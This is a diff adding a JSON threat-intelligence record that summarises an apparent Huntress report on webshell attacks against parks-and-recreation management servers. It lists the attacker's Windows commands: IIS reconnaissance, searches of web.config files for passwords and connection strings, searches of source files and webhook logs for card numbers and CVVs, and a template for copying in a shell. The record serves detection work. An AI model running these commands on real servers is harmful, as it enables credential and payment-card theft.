@@ -1,0 +1,239 @@
+{
+ "id": "2026-09-30-huntress-determined-attacker-uploads-malicious-webshells-to-parks-and",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Determined Attacker Uploads Malicious Webshells to Parks and Rec Management Platform Servers",
+ "url": "https://www.huntress.com/blog/parks-recreation-platform-webshell-attack",
+ "published": "2026-09-30",
+ "summary": "Huntress SOC found a threat actor exploiting a file upload flaw in recreation management to breach 3 municipal servers and steal payment data.",
+ "techniques": [],
+ "cves": [
+  "CVE-2026-142748"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo %USERPROFILE%",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo %APP_POOL_ID%",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c type C:\\Windows\\System32\\drivers\\etc\\hosts",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c netstat -ano | findstr LISTENING",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c wmic process where \"name='w3wp.exe'\" get ProcessId,CommandLine /format:list",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c tasklist /fi \"imagename eq w3wp.exe\"",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c %windir%\\system32\\inetsrv\\appcmd.exe list sites",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c %windir%\\system32\\inetsrv\\appcmd.exe list vdirs",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c %windir%\\system32\\inetsrv\\appcmd.exe list app",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -NoProfile -Command \"Import-Module WebAdministration -ErrorAction SilentlyContinue; Get-Website | Format-List *; Get-WebBinding | Format-Table -AutoSize\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c dir /b E:\\Content\\info\\App_Code\\*DB* E:\\Content\\info\\App_Code\\*Sql* E:\\Content\\info\\App_Code\\*Data* 2>nul",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /i /c:\"connectionString\" /c:\"ConnectionString\" /c:\"password\" /c:\"Password\" /c:\"Data Source\" E:\\Content\\info\\web.config",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /i /n \"connectionString Data Source Initial Catalog User ID Password\" E:\\Content\\management\\web.config",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /s /i /n \"connectionString ConnectionString SqlConnection Data Source Initial Catalog\" E:\\Content\\info\\App_Code\\*.cs",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /s /i /m /c:\"CVV\" /c:\"CardNumber\" /c:\"CreditCard\" /c:\"CCNumber\" /c:\"CardNum\" /c:\"ExpMonth\" /c:\"ExpYear\" /c:\"Expiration\" E:\\Content\\info\\*.aspx E:\\Content\\info\\*.cs E:\\Content\\info\\*.vb 2>nul",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /s /i /m /c:\"CVV\" /c:\"CardNumber\" /c:\"CreditCard\" /c:\"CCNumber\" /c:\"CardNum\" E:\\Content\\management\\*.aspx E:\\Content\\management\\*.cs E:\\Content\\management\\*.vb 2>nul",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /s /i /c:\"CVV\" /c:\"CardNumber\" /c:\"CreditCard\" E:\\Content\\info\\*.config 2>nul",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /s /i /m \"AuthorizeNet Fortis CardConnect BluePay PayPal Braintree Stripe\" E:\\Content\\info\\*.*",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c dir /o-d /b E:\\Content\\info\\_fortis\\Webhooks\\*.txt",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c \"for /f %i in ('dir /b /o-d E:\\Content\\info\\_fortis\\Webhooks\\*.txt') do @type E:\\Content\\info\\_fortis\\Webhooks\\%i & @echo ----END---- & @goto :done & :done\" 500 (errored)",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c type E:\\Content\\info\\_fortis\\Webhooks\\2026_09_08_REDACTED.txt",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c findstr /i \"exp_date exp_month exp_year expiration cvv first_six last_four card_number\" E:\\Content\\info\\_fortis\\Webhooks\\2026_09_08_REDACTED.txt",
+   "program": "cmd.exe",
+   "section": "Access granted: Recon and payment data theft"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c dir /b E:\\Websites_Other",
+   "program": "cmd.exe",
+   "section": "Act 2: Quiet and efficient on the second server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c dir /b E:\\Websites\\REDACTED\\http",
+   "program": "cmd.exe",
+   "section": "Act 2: Quiet and efficient on the second server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c dir /s /b E:\\Websites\\REDACTED\\*78099729* 2>nul",
+   "program": "cmd.exe",
+   "section": "Act 2: Quiet and efficient on the second server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -NoProfile -Command \"Get-ChildItem E:\\Websites\\REDACTED -Recurse -Filter <redacted accountID>_<redacted memberID>_*.aspx -EA 0 | Select -Expand FullName\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Act 2: Quiet and efficient on the second server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c whoami&hostname",
+   "program": "cmd.exe",
+   "section": "Act 3: Deliberately stealthy on the third server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "findstr /s /i /m \"secure.REDACTED\" E:\\Content\\info\\App_Code\\*.cs 2>nul",
+   "program": "findstr.exe",
+   "section": "Act 3: Deliberately stealthy on the third server"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c if not exist \"<dir>\" mkdir \"<dir>\" & copy /y \"<shell>\" \"<target>\"",
+   "program": "cmd.exe",
+   "section": "Act 3: Deliberately stealthy on the third server"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\plant_ccrtc_mousewheel.ps1",
+   "section": "Act 4: Back for the encore on the third server"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\plant_ccrtc_fast.ps1.ps1",
+   "section": "Act 4: Back for the encore on the third server"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\ccrtc_sdk_init.js",
+   "section": "Act 4: Back for the encore on the third server"
+  }
+ ]
+}
